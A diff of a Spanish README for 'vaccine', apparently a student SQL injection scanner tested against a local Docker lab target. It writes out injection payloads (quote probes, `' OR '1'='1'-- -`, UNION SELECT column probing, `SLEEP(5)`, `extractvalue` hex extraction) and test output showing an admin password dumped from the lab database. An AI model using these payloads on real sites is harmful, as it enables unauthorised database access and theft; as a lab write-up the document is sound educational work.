@@ -726,14 +924,10 @@ $ docker exec vaccine_scanner head -n 28 /tmp/demo.json
 ```
 
 Detrás vienen los datos extraídos (`"data"`: versión, base, tablas con sus
-columnas y filas).
+columnas y filas). La prueba automática comprueba que el fichero guarda el
+*payload* real de UNION.
 
-En la primera versión el `"payload"` de UNION era la descripción
-(`"4 columns, reflected at position 1"`), y el enunciado pide el *payload*
-usado. Ahora `"payload"` es la cadena que se mandó de verdad, como en las otras
-técnicas, y la descripción va en `"detail"`.
-
-### Bonus: cabeceras
+### 7.7 Bonus: cabeceras
 
 `--user-agent` y `--cookie` cambian las cabeceras de todas las peticiones:
 
@@ -744,7 +938,56 @@ $ docker exec vaccine_scanner vaccine --cookie "session=abc" --user-agent "Mozil
 
 ---
 
-## Cómo se ha comprobado (`make test`)
+## Epílogo
+
+### El programa por partes
+
+[`vaccine`](../vaccine) repite los pasos anteriores sobre **cada parámetro**.
+Con lo que se ha ido viendo, el recorrido por parámetro es: error-based,
+booleana, UNION y temporal; si hay motor reconocido, `exploit` pide versión,
+base, tablas, columnas de cada tabla y el volcado.
+
+- **Error-based.** Se añade al valor, en orden, `'`, `"`, `')`, `';`, `"))` y
+  `` ` ``. La primera respuesta con una firma conocida marca el parámetro y el
+  motor. Firmas: MySQL (*"SQL syntax ... MySQL"*, *"check the manual..."*),
+  SQLite (`sqlite3.OperationalError`, *"unrecognized token"*, *"near
+  "...": syntax error"*), PostgreSQL (`PSQLException`, *"unterminated quoted
+  string"*), MS SQL Server (*"Unclosed quotation mark"*, `SqlClient`) y Oracle
+  (`ORA-xxxxx`). Las cinco permiten **reconocer** cinco motores, pero solo
+  MySQL y SQLite tienen dialecto para extraer datos; y en este laboratorio solo
+  esos dos se pueden probar.
+- **Boolean-based blind.** Cuatro parejas verdadera/falsa en total
+  (`AND`/`OR` por contexto numérico/cadena): `AND 1=1`/`AND 1=2`,
+  `OR 1=1`/`OR 1=2`, `' AND '1'='1`/`' AND '1'='2` y
+  `' OR '1'='1'-- -`/`' OR '1'='2'-- -`. Se acepta si las dos páginas
+  normalizadas no son iguales, ninguna es un error, una se parece más del 95 %
+  a la original y la repetición da las mismas dos páginas.
+- **UNION-based.** `ORDER BY` hasta el primer fallo (tope 15, si se alcanza se
+  descarta), luego `UNION SELECT` con marcadores `qZx0qZx`, `qZx1qZx`, ... y se
+  busca cuál aparece. Una respuesta con firma de error no cuenta como reflejo.
+- **Time-based blind.** `valor AND SLEEP(5)-- -` y `valor' AND SLEEP(5)-- -`;
+  tarda 4 s o más y la original no: es inyectable y el motor es MySQL. Solo se
+  prueba con MySQL.
+- **Extraer: `extract(expr)`.** Por UNION si hay columna reflejada (con
+  centinelas `VxV`) y, si no y es MySQL, por `extractvalue` con `HEX()`/`MID()`
+  a trozos de 24 dígitos.
+- **Fichero de resultados.** JSON con histórico, escritura atómica; el
+  `"payload"` es la cadena real y `"detail"` la descripción.
+
+### Resumen: requisitos y cómo se cumplen
+
+| Requisito | Cómo |
+|---|---|
+| `vaccine [-oX] URL` | `argparse`: `-o` fichero de datos, `-X` método. |
+| GET y POST | GET usa los parámetros de la query; POST, los de `--data`. |
+| Fichero de almacenamiento, creado en la 1ª ejecución | `-o` o `vaccine_results.json`; cada ejecución se **añade** (JSON). |
+| ≥ 2 técnicas | Cuatro: error, booleana a ciegas, UNION y temporal a ciegas (esta, solo MySQL). |
+| ≥ 2 motores | MySQL y SQLite: detección y extracción. PostgreSQL, SQL Server y Oracle: solo se reconocen por el error (sin probar aquí). |
+| Si es vulnerable: parámetros, payload, bases, tablas, columnas, dump | Se imprime y se guarda en el fichero (el *payload* real de cada técnica; el volcado completo también por `extractvalue`, a trozos en hexadecimal). |
+| Sin librerías que automaticen inyección | Solo biblioteca estándar; los payloads se construyen a mano. `PyMySQL` lo usa el **objetivo**, no la herramienta. |
+| README y pruebas | `README.md` y `make test`. |
+
+### Cómo se comprueba (`make test`)
 
 `tools/test.sh` se ejecuta en el host y lanza el scanner contra el objetivo.
 Cada comprobación imprime `PASS`/`FAIL`:
@@ -767,11 +1010,27 @@ Cada comprobación imprime `PASS`/`FAIL`:
   fichero guarda **histórico** (dos ejecuciones → dos entradas).
 
 Cada arreglo de la sección 7 tiene su prueba, y cada una se ha visto fallar:
-con el `vaccine` anterior copiado al contenedor, el mismo `tools/test.sh` da
-`29 passed, 8 failed` (justo las 8 comprobaciones nuevas de opciones, *payload*
-de UNION, booleana en el login y extracción por `username`). Con el actual
-(se filtran las líneas de las comprobaciones; el resto es la salida de cada
-escaneo):
+con el `vaccine` anterior (el de `2d36454`) copiado sobre
+`/usr/local/bin/vaccine` del contenedor, el mismo `tools/test.sh` falla justo
+en las comprobaciones de los arreglos. Con el contenedor limpio de ficheros
+`/tmp/*.json` (si no, el JSON de una ejecución anterior puede enmascarar un
+fallo):
+
+```
+$ make test 2>&1 | grep -E '^(  FAIL|[0-9]+ passed)'
+  FAIL  -X PUT is refused with exit 1
+  FAIL  an unknown option exits 1, not 2
+  FAIL  storage keeps the real UNION payload
+  FAIL  boolean-based detects the login
+  FAIL  tables split correctly
+  FAIL  users columns listed
+  FAIL  admin password dumped
+  FAIL  last row read (dump past 32 chars)
+29 passed, 8 failed.
+```
+
+Con el actual (se filtran las líneas de las comprobaciones; el resto es la
+salida de cada escaneo):
 
 ```
 $ make test 2>&1 | grep -E '^(==|  PASS|  FAIL|[0-9]+ passed)'
@@ -823,20 +1082,7 @@ $ make test 2>&1 | grep -E '^(==|  PASS|  FAIL|[0-9]+ passed)'
 37 passed, 0 failed.
 ```
 
-## Resumen: requisitos y cómo se cumplen
-
-| Requisito | Cómo |
-|---|---|
-| `vaccine [-oX] URL` | `argparse`: `-o` fichero de datos, `-X` método. |
-| GET y POST | GET usa los parámetros de la query; POST, los de `--data`. |
-| Fichero de almacenamiento, creado en la 1ª ejecución | `-o` o `vaccine_results.json`; cada ejecución se **añade** (JSON). |
-| ≥ 2 técnicas | Cuatro: error, booleana a ciegas, UNION y temporal a ciegas (esta, solo MySQL). |
-| ≥ 2 motores | MySQL y SQLite: detección y extracción. PostgreSQL, SQL Server y Oracle: solo se reconocen por el error (sin probar aquí). |
-| Si es vulnerable: parámetros, payload, bases, tablas, columnas, dump | Se imprime y se guarda en el fichero (el *payload* real de cada técnica; el volcado completo también por `extractvalue`, a trozos en hexadecimal). |
-| Sin librerías que automaticen inyección | Solo biblioteca estándar; los payloads se construyen a mano. `PyMySQL` lo usa el **objetivo**, no la herramienta. |
-| README y pruebas | `README.md` y `make test`. |
-
-## Preguntas clave
+### Preguntas clave
 
 | Pregunta | Respuesta corta |
 |---|---|
@@ -852,11 +1098,10 @@ $ make test 2>&1 | grep -E '^(==|  PASS|  FAIL|[0-9]+ passed)'
 | ¿Por qué `table_schema=database()`? | En MySQL hay otras tablas con el mismo nombre (`performance_schema.users`). |
 | ¿Por qué nombres en hex? | En MySQL `0x...` es una cadena sin comillas: el payload no depende de que se acepten. |
 | ¿Y si no hay error ni cambio visible? | Queda la temporal (`SLEEP`): a ciegas del todo. |
+| ¿Por qué no un umbral de parecido en la booleana? | En el login las dos páginas se parecen un 97,2 %: se compara igualdad y se repite la petición. |
 | ¿Usaste sqlmap? | No: lo prohíbe el enunciado. Todo a mano con `urllib`. |
 
----
-
-## Para qué sirve en el mundo real
+### Para qué sirve en el mundo real
 
 **Caso de uso.** La **inyección SQL** es una de las vulnerabilidades web más
 críticas (OWASP Top 10). Esta herramienta detecta y explota el fallo desde una
